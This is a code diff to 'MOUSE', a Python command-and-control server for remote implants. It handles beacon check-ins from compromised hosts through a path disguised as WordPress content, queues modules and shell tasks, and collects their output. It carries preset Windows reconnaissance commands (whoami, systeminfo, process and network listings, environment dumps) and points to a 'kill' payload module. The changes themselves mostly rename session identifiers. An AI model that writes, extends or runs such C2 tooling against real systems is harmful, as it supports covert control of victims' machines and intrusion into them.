@@ -5,6 +5,7 @@ import os
 import threading
 import base64
 import time
+import random
 from rich.console import Console
 from rich.table import Table
 from prompt_toolkit import PromptSession
@@ -32,8 +33,51 @@ DOMAIN = "192.168.1.66"
 
 SESSIONS = {}
 SESSION_LOCK = threading.Lock()
-SESSION_COUNTER = 1
 CURRENT_SESSION_ID = None
+
+_MOUSE_DIR = os.path.dirname(os.path.abspath(__file__))
+_ADJECTIVES_PATH = os.path.join(_MOUSE_DIR, 'adjectives.txt')
+_ENOUNS_PATH = os.path.join(_MOUSE_DIR, 'enouns.txt')
+_SESSION_WORDS = None
+_SESSION_WORDS_LOCK = threading.Lock()
+
+
+def _load_session_word_lists():
+    adj, nouns = [], []
+    try:
+        with open(_ADJECTIVES_PATH, encoding='utf-8', errors='replace') as f:
+            adj = [line.strip() for line in f if line.strip()]
+    except OSError:
+        pass
+    try:
+        with open(_ENOUNS_PATH, encoding='utf-8', errors='replace') as f:
+            nouns = [line.strip() for line in f if line.strip()]
+    except OSError:
+        pass
+    return adj, nouns
+
+
+def _session_words():
+    global _SESSION_WORDS
+    with _SESSION_WORDS_LOCK:
+        if _SESSION_WORDS is None:
+            _SESSION_WORDS = _load_session_word_lists()
+        return _SESSION_WORDS
+
+
+def _alloc_session_id():
+    adj, nouns = _session_words()
+    if not adj or not nouns:
+        alphabet = 'abcdefghijklmnopqrstuvwxyz'
+        while True:
+            sid = ''.join(random.choices(alphabet, k=8))
+            if sid not in SESSIONS:
+                return sid, sid
+    while True:
+        raw = f"{random.choice(adj)}{random.choice(nouns)}"
+        sid = raw.lower()
+        if sid not in SESSIONS:
+            return sid, raw
 
 
 BEACON_PATH = '/share/wp-content/files/'
@@ -56,7 +100,7 @@ MODULE_DESC = {
 PRESETS = {
     'ppid': 'powershell -nop -c "$a=Get-CimInstance Win32_Process;$m=$a|?{$_.ProcessId -eq $PID};$c=$a|?{$_.ProcessId -eq $m.ParentProcessId};$h=$a|?{$_.ProcessId -eq $c.ParentProcessId};$h.Name+\' PID:\'+[string]$h.ProcessId"',
     'info': 'hostname & whoami & systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type" /C:"System Locale"',
-    'ps': 'tasklist /v /fo list',
+    'ps': 'tasklist /v',
     'netstat': 'netstat -ano',
     'env': 'set',
     'drives': 'fsutil fsinfo drives',
@@ -100,8 +144,9 @@ def load_modules():
 
 
 class Session:
-    def __init__(self, session_id, ip):
+    def __init__(self, session_id, ip, display_id=None):
         self.id = session_id
+        self.display_id = display_id if display_id is not None else session_id
         self.ip = ip
         self.last_checkin = time.time()
         self.task_queue = []
@@ -156,15 +201,17 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
             with SESSION_LOCK:
                 session = get_session_by_ip(client_ip)
                 if not session:
-                    global SESSION_COUNTER
-                    session = Session(SESSION_COUNTER, client_ip)
-                    SESSIONS[SESSION_COUNTER] = session
-                    SESSION_COUNTER += 1
+                    sid, disp = _alloc_session_id()
+                    session = Session(sid, client_ip, disp)
+                    SESSIONS[sid] = session
                     new_session = True
             if new_session:
-                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ [/grey58][red3]☼[/red3] [grey58]{session.id}: [/grey58][sky_blue2]{client_ip}\n[/sky_blue2]")
+                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ [/grey58][red3]☼[/red3] [grey58]{session.display_id}: [/grey58][sky_blue2]{client_ip}\n[/sky_blue2]")
                 if hasattr(C2Handler, '_pt_completer') and C2Handler._pt_completer:
-                    C2Handler._pt_completer.words = COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) + [str(s) for s in SESSIONS.keys()]
+                    C2Handler._pt_completer.words = (
+                        COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
+                        + [s.display_id for s in SESSIONS.values()]
+                    )
             
             session.checkin()
 
@@ -273,26 +320,27 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
 
         if self.path.endswith('/results'):
             content_length = int(self.headers.get('Content-Length', 0))
-            if content_length > 0:
-                output = self.rfile.read(content_length)
-                try:
-                    decoded = output.decode('utf-8', errors='replace')
-                except:
-                    decoded = str(output)
-                
-                client_ip = self.client_address[0]
-                session = get_session_by_ip(client_ip)
-                if session:
-                    session.checkin()
-                    if not session.cmd_capable:
-                        session.cmd_capable = True
-                        session.loaded_modules.add('pipes')
+            output = self.rfile.read(content_length) if content_length > 0 else b''
+            try:
+                decoded = output.decode('utf-8', errors='replace') if output else ''
+            except Exception:
+                decoded = str(output) if output else ''
+
+            client_ip = self.client_address[0]
+            session = get_session_by_ip(client_ip)
+            display = decoded if decoded else '(empty)'
+            if session:
+                session.checkin()
+                if not session.cmd_capable:
+                    session.cmd_capable = True
+                    session.loaded_modules.add('pipes')
+                if decoded:
                     _parse_fingerprint(session, decoded)
-                    w = console.width
-                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{decoded}\n[grey50]{'═'*w}[/grey50]")
-                else:
-                    w = console.width
-                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{decoded}\n[grey50]{'═'*w}[/grey50]")
+                w = console.width
+                log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]")
+            else:
+                w = console.width
+                log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]")
             
             try:
                 self.send_response(200)
@@ -313,11 +361,11 @@ COMMANDS = ['mice', 'sessions', 'use', 'back', 'modules', 'task', 'download', 'h
 class MouseLexer(Lexer):
     def lex_document(self, document):
         all_cmds = set(COMMANDS) | set(PRESETS.keys()) | set(MODULES.keys())
-        session_ids = {str(sid) for sid in SESSIONS.keys()}
+        session_ids = set(SESSIONS.keys())
         def get_line(lineno):
             line = document.lines[lineno]
             words = line.split(None, 1)
-            if words and (words[0].lower() in all_cmds or words[0] in session_ids):
+            if words and (words[0].lower() in all_cmds or words[0].lower() in session_ids):
                 cmd_len = len(words[0])
                 return [('class:cmd', line[:cmd_len]), ('', line[cmd_len:])]
             return [('', line)]
@@ -363,7 +411,7 @@ def command_input_thread():
 
             elif base_cmd == 'help':
                 console.print("[grey74]  mice              - list mice[/]")
-                console.print("[grey74]  use <id>          - select mouse[/]")
+                console.print("[grey74]  use <token>       - select mouse (adj+noun id)[/]")
                 console.print("[grey74]  back              - deselect mouse[/]")
                 console.print("[grey74]  mode (raw/ps)     - get/set command mode[/]")
                 console.print("[grey74]  modules           - list available modules[/]")
@@ -377,7 +425,7 @@ def command_input_thread():
 
             elif base_cmd == 'mice' or base_cmd == 'sessions':
                 table = Table(border_style="grey35", header_style="grey50")
-                table.add_column("ID", style="red3", justify="center")
+                table.add_column("Token", style="red3", justify="center")
                 table.add_column("Host", style="grey58")
                 table.add_column("User", style="grey74")
                 table.add_column("OS", style="grey58")
@@ -386,24 +434,22 @@ def command_input_thread():
                 table.add_column("Seen", style="sky_blue2")
                 for s in SESSIONS.values():
                     last_seen = time.time() - s.last_checkin
-                    table.add_row(str(s.id), s.hostname or '-', s.user or '-', s.os or '-', s.locale or '-', s.ip, f"{last_seen:.0f}s")
+                    table.add_row(s.display_id, s.hostname or '-', s.user or '-', s.os or '-', s.locale or '-', s.ip, f"{last_seen:.0f}s")
                 console.print(table)
                 continue
 
             elif base_cmd == 'use':
                 if len(parts) > 1:
-                    try:
-                        target_id = int(parts[1])
-                        if target_id in SESSIONS:
-                            CURRENT_SESSION_ID = target_id
-                            PROMPT_TEXT = f"𓊆{target_id}𓊇 MOUSE ► "
-                            console.print(f"[grey58]\n ╰› {target_id}\n[/grey58]")
-                        else:
-                            console.print("[-] Invalid session ID", style="red")
-                    except ValueError:
-                        console.print("[-] Please specify a numeric session ID", style="red")
+                    tid = parts[1].lower()
+                    if tid in SESSIONS:
+                        CURRENT_SESSION_ID = tid
+                        d = SESSIONS[tid].display_id
+                        PROMPT_TEXT = f"𓊆{d}𓊇 MOUSE ► "
+                        console.print(f"[grey58]\n ╰› {d}\n[/grey58]")
+                    else:
+                        console.print("[-] Invalid session token", style="red")
                 else:
-                    console.print("[-] Usage: use <id>", style="red")
+                    console.print("[-] Usage: use <token>", style="red")
                 continue
 
             elif base_cmd == 'back':
@@ -413,7 +459,10 @@ def command_input_thread():
 
             elif base_cmd == 'modules':
                 load_modules()
-                pt_completer.words = COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) + [str(s) for s in SESSIONS.keys()]
+                pt_completer.words = (
+                    COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
+                    + [s.display_id for s in SESSIONS.values()]
+                )
                 if not MODULES:
                     console.print("[-] No modules found in modules/", style="red")
                 else:
@@ -445,14 +494,12 @@ def command_input_thread():
                     console.print(f"[*] Current mode: {session.mode}", style="grey74")
                 continue
 
-            if base_cmd.isdigit():
-                target_id = int(base_cmd)
-                if target_id in SESSIONS:
-                    CURRENT_SESSION_ID = target_id
-                    PROMPT_TEXT = f"𓊆{target_id}𓊇 MOUSE ► "
-                    console.print(f"[grey58]\n ╰› {target_id}\n[/grey58]")
-                else:
-                    console.print("[-] Invalid session ID", style="red")
+            if base_cmd in SESSIONS:
+                tid = base_cmd
+                CURRENT_SESSION_ID = tid
+                d = SESSIONS[tid].display_id
+                PROMPT_TEXT = f"𓊆{d}𓊇 MOUSE ► "
+                console.print(f"[grey58]\n ╰› {d}\n[/grey58]")
                 continue
 
             if CURRENT_SESSION_ID is None:
@@ -468,6 +515,10 @@ def command_input_thread():
                     mod_path = MODULES[base_cmd]
                     session.task_queue.append(mod_path)
                     console.print(f"[𝒊] Queued module: {base_cmd}", style="grey50")
+                continue
+
+            if base_cmd == 'kill':
+                console.print("[-] modules/kill.bin missing — assemble asm/asm-kill.asm into modules/", style="red")
                 continue
 
             if base_cmd in PRESETS:
